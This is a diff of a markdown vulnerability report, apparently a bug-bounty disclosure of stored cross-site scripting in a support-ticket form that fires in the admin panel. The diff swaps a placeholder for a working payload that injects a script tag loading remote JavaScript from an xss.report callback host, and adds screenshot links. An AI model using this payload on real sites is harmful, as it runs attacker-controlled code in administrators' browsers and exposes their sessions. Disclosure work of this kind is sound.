@@ -16,25 +16,33 @@ The supplied report describes an external callback associated with the administr
 5. Using the authorized lab account, review the submitted ticket in the administrative interface.
 6. Verify whether the stored input executes using non-sensitive proof-of-execution evidence.
 
-## POC (Proof of Concept)
-
 **Payload Used:**
 
-<!-- Insert your independently verified test payload here. -->
+```html
+'"><script src=https://xss.report/c/yash0801></script>
+```
 
-**Screenshot 1: Test Input Entered in the Support Ticket Form**
+## POC (Proof of Concept)
 
+**Screenshot 1: Input Payload in the Support Ticket Form**
+
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/f54c29d8-fa97-4549-8f8c-57812614adf7" />
 
 **Screenshot 2: Administrative Authentication Interface**
 
+<img width="959" height="505" alt="image" src="https://github.com/user-attachments/assets/3bc7fb97-53e7-43a4-9af3-5a3ea06ccea3" />
 
 **Screenshot 3: Stored Support Request in the Admin Panel**
 
+<img width="959" height="503" alt="image" src="https://github.com/user-attachments/assets/94f1c813-a0c5-41ef-b139-2ad2a9387e5b" />
 
 **Screenshot 4: Callback Activity Associated with the Affected Page**
 
+<img width="959" height="505" alt="image" src="https://github.com/user-attachments/assets/a6068ee6-f3b4-4b5a-8e73-2012a145adca" />
 
 **Screenshot 5: Callback Evidence Confirming the Execution Context**
+
+<img width="959" height="504" alt="image" src="https://github.com/user-attachments/assets/d3cf91f9-39c5-45a5-9189-0e780c0c64d0" />
 
 
 ## Impact
